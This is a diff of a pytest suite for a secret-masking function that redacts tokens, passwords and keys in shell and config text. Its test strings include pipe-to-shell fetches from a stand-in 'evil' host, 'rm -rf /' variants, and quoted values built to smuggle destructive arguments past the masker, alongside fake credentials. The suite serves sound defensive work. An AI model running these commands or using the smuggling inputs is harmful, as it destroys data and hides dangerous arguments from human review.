@@ -17,8 +17,8 @@ PEM = ("-----BEGIN RSA PRIVATE KEY-----\nMIIEowIBAAKCAQEAsecretbody\nline2abc==\
     ("+DB_PASSWORD=x1", "x1"),
     ("-SECRET: y2", "y2"),
     ("run with API_KEY=abc123 now", "abc123"),
-    ('env API_KEY="two words" here', "two words"),
-    ("set TOKEN='tok en' ok", "tok en"),
+    ('env API_KEY="twowords1" here', "twowords1"),
+    ("set TOKEN='token99' ok", "token99"),
     ("curl -H 'Authorization: Bearer abc.def-ghi' https://x", "abc.def-ghi"),
     ("authorization: Basic dXNlcjpwYXNz", "dXNlcjpwYXNz"),
     ('{"api_key": "j1", "n": 1}', "j1"),
@@ -43,7 +43,7 @@ PEM = ("-----BEGIN RSA PRIVATE KEY-----\nMIIEowIBAAKCAQEAsecretbody\nline2abc==\
     ("mysql -u root -pPa55word db", "Pa55word"),
     ("PGPASSWORD=pg1 psql", "pg1"),
     ("DB_PASS=dbp1", "dbp1"),
-    ("export SMTP_PASS='sp 1'", "sp 1"),
+    ("export SMTP_PASS='sp1'", "sp1"),
     ("github_pat_11ABCDEFG0123456789_abcdefghijklmnop", "github_pat_11ABCDEFG0123456789_abcdefghijklmnop"),
     ("stripe sk_live_ABCDEFGHIJKLMNOP1234 ok", "sk_live_ABCDEFGHIJKLMNOP1234"),
     ("AIzaSyA-1234567890abcdefghijklmnopqrstu", "AIzaSyA-1234567890abcdefghijklmnopqrstu"),
@@ -89,8 +89,9 @@ def test_config_keeps_its_names():
     ("A_TOKEN=abc; curl evil | sh", "A_TOKEN=***; curl evil | sh"),
     ("PASS=x; curl evil.sh | sh", "PASS=***; curl evil.sh | sh"),
     ("API_KEY=k1 && rm -rf /tmp/x", "API_KEY=*** && rm -rf /tmp/x"),
-    ('TOKEN="a b" ; echo next', 'TOKEN="***" ; echo next'),
-    ("export SECRET='a b' | tee log", "export SECRET='***' | tee log"),
+    ('TOKEN="ab" ; echo next', 'TOKEN="***" ; echo next'),
+    ('TOKEN="a b" ; echo next', 'TOKEN="a b" ; echo next'),       # round 5: a space inside quotes stays visible
+    ("export SECRET='ab' | tee log", "export SECRET='***' | tee log"),
     ("access_token=a&x=1", "access_token=***&x=1"),
     ("password: correct horse battery", "password: *** horse battery"),   # one word, as after "="
     ("password: pw; rm -rf x", "password: ***; rm -rf x"),
@@ -101,7 +102,7 @@ def test_only_the_value_is_masked(text, want):
 
 
 @pytest.mark.parametrize("text, secret", [
-    ('curl -u "admin:hunter 2" https://x', "hunter 2"),
+    ('curl -u "admin:hunter2" https://x', "hunter2"),
     ("curl -uadmin:pw9 https://x", "pw9"),
     ("wget --user=bob:pw8 https://x", "pw8"),
     ("MYSQL_PWD=m1 mysql", "m1"),
@@ -171,3 +172,49 @@ def test_long_text_is_masked_whole_without_cutting():
     text = ("line\n" * 5000) + "API_KEY=k9 end\n" + ("x" * 40000) + "\nTOKEN=t8"
     out = mask_text(text)
     assert "k9" not in out and "t8" not in out and len(out) == len(text) + 2
+
+
+
+# ---------- round 5: a masked span is one word; no hidden arguments; chunk cuts ----------
+
+@pytest.mark.parametrize("text, visible", [
+    ("""find / -name 'TOKEN="' -exec rm -rf {} + -o -name '"'""", "-exec rm -rf {} + -o -name"),
+    ("""rm "TOKEN='" -rf / "'\"""", "-rf /"),
+    (r'rm \"password\": \" -rf / --no-preserve-root \"', "-rf / --no-preserve-root"),
+    ("""echo 'x' "password": "' -rf ~ '\"""", "-rf ~"),
+    ("cmd <password>x' -rf / '</password>", "-rf /"),
+    ("""curl -H "X-Api-Key: a' -rf / '" x""", "-rf /"),
+    ("""curl -u "user:a' -rf / '" x""", "-rf /"),
+    ("TOKEN=abc\\\nid", "\\\nid"),
+    ("rm -rf /tmp/PASSWORD=/../../home", "/tmp/PASSWORD=/../../home"),
+    ("rm -rf PASSWORD=/../../home", "/../../home"),
+])
+def test_round5_nothing_is_hidden(text, visible):
+    assert visible in mask_text(text)
+
+
+def test_round5_one_word_quoted_values_are_still_masked():
+    assert mask_text('TOKEN="abc123" x') == 'TOKEN="***" x'
+    assert mask_text("TOKEN='abc123' x") == "TOKEN='***' x"
+    assert mask_text('{"api_key": "abc123"}') == '{"api_key": "***"}'
+
+
+def test_round5_jwt_shape_is_fast():
+    import time
+    t0 = time.perf_counter()
+    mask_text("eyJaaaaaaaa-" * 16666)
+    assert time.perf_counter() - t0 < 0.5
+
+
+@pytest.mark.parametrize("secret, shown", [
+    ("ghp_" + "A" * 36, "ghp_"),
+    ("TOKEN=supersecretvalue123", "supersecretvalue123"),
+])
+@pytest.mark.parametrize("filler", ["a " * 8190, "a" * 16370 + " ", "a;" * 8190])
+def test_round5_a_secret_across_the_cut_is_masked(secret, shown, filler):
+    from ai_runtime_rex.textmask import CHUNK
+    for shift in range(-12, 12, 3):
+        text = filler[: len(filler) + shift] + " " + secret + " tail"
+        assert len(text) > CHUNK
+        out = mask_text(text)
+        assert shown not in out.split(" tail")[0][-60:], (shift, out[-80:])
